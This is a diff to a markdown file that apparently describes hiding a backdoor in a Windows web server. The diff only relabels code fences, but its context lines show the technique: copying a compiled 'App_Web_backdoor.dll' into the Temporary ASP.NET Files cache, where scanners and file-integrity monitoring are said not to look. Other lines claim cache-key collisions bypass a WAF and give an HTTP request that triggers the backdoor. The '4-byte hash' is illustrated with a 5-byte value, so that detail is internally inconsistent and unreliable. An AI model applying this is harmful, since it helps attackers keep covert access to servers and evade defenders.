@@ -32,7 +32,7 @@ No web root files touched. Most scanners/FIM ignore cache dir.
 
 For `http://target.example.com/index.aspx`:
 
-```
+```text
 AppID:         /LM/W3SVC/1/ROOT
 Cache root:    C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Temporary ASP.NET Files\root\
 Cache dir:     <root>\<hash1>\<hash2>\
@@ -102,7 +102,7 @@ Copy-Item .\App_Web_backdoor.dll `
 ASP.NET cache uses **4-byte hash** of virtual path → birthday collisions
 trivial:
 
-```
+```text
 /admin/index.aspx       → cache key: 0xA583524842   (blocked by WAF)
 /a583524842/index.aspx  → same cache key             (not blocked)
 ```
@@ -124,7 +124,7 @@ for ($i = 0; $i -lt [int]::MaxValue; $i++) {
 
 **Trigger backdoor:**
 
-```
+```http
 GET /about.aspx HTTP/1.1
 Host: target.example.com
 
@@ -134,7 +134,7 @@ HTTP/1.1 200 OK
 
 **Cache path for Default Web Site:**
 
-```
+```text
 Physical path:  C:\inetpub\wwwroot
 AppID:          /LM/W3SVC/1/ROOT
 Compiled file:  about.aspx.compiled
